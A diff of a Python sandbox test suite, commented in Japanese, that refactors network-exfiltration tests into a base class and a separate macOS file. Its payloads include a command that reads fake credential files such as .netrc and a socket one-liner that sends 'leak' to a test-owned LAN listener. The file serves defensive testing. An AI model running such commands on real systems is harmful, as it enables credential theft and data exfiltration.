@@ -6,7 +6,8 @@ run_oracle() は npx vitest を、run_checks() は設定のチェック（npm ru
 役が裏のプロセスを残す形を本物のプロセスで作る。本物のモデル・本物の資格情報・外のネットには触れない：
   - 「資格情報」は一時フォルダに置いた偽物（作業のフォルダの外・偽の HOME の ~/.config/gh など）
   - 「外の相手」は、この機械の localhost でないアドレス（LAN の IP）で、テストが自分で待ち受ける口
-合格の条件：害が残らない（読めない・つながらない・外に書けない・裏のプロセスが物差しを書き換えない）。
+合格の条件：害が残らない（読めない・外に書けない・裏のプロセスが物差しを書き換えない）。
+つながりの2本は、macOS の砂場の限界として limits_46_macos_lan.py に分けた（CI は拾わない）。
 """
 import os
 import shutil
@@ -63,7 +64,8 @@ class Listener:
         self.srv.close()
 
 
-class RunnerRunsRepoCode(unittest.TestCase):
+class RepoCodeBase(unittest.TestCase):
+    """土台（テストは持たない）。limits_46_macos_lan.py も使う。"""
     runner = None
 
     @classmethod
@@ -120,6 +122,22 @@ class RunnerRunsRepoCode(unittest.TestCase):
         except Exception as e:   # 止める側に倒れて例外で終わったのなら、それでよい（害を見る）
             self.stopped = e
 
+    # ---------- (b) localhost でない相手につなぐ（テストは limits_46_macos_lan.py） ----------
+    def net_attack(self, step):
+        ip = lan_ip()
+        if not ip:
+            self.skipTest("localhost でないアドレスが、この機械に無い")
+        lst = Listener(ip)
+        try:
+            self.payload(f"python3 -c \"import socket; s=socket.create_connection(('{ip}', {lst.port}), 3); s.sendall(b'leak')\" 2>/dev/null")
+            self.run_step(step)
+            lst.t.join(4)
+        finally:
+            lst.close()
+        self.assertFalse(lst.got, f"{step} の中で、src のコードが localhost でない相手（この機械の LAN のアドレス）につながり、送れた")
+
+
+class RunnerRunsRepoCode(RepoCodeBase):
     # ---------- (a) 資格情報を読む ----------
     def read_attack(self, step, rel):
         self.payload(f"cat '{self.home / rel}' > src/.evidence 2>/dev/null")
@@ -142,26 +160,6 @@ class RunnerRunsRepoCode(unittest.TestCase):
 
     def test_AC2_oracle_reads_netrc(self):
         self.read_attack("oracle", ".netrc")
-
-    # ---------- (b) localhost でない相手につなぐ ----------
-    def net_attack(self, step):
-        ip = lan_ip()
-        if not ip:
-            self.skipTest("localhost でないアドレスが、この機械に無い")
-        lst = Listener(ip)
-        try:
-            self.payload(f"python3 -c \"import socket; s=socket.create_connection(('{ip}', {lst.port}), 3); s.sendall(b'leak')\" 2>/dev/null")
-            self.run_step(step)
-            lst.t.join(4)
-        finally:
-            lst.close()
-        self.assertFalse(lst.got, f"{step} の中で、src のコードが localhost でない相手（この機械の LAN のアドレス）につながり、送れた")
-
-    def test_AC2_oracle_connects_non_localhost(self):
-        self.net_attack("oracle")
-
-    def test_AC2_checks_connect_non_localhost(self):
-        self.net_attack("checks")
 
     # ---------- (c) 作業のフォルダの外・.git/ に書く ----------
     def test_AC2_oracle_writes_outside_work_folder(self):
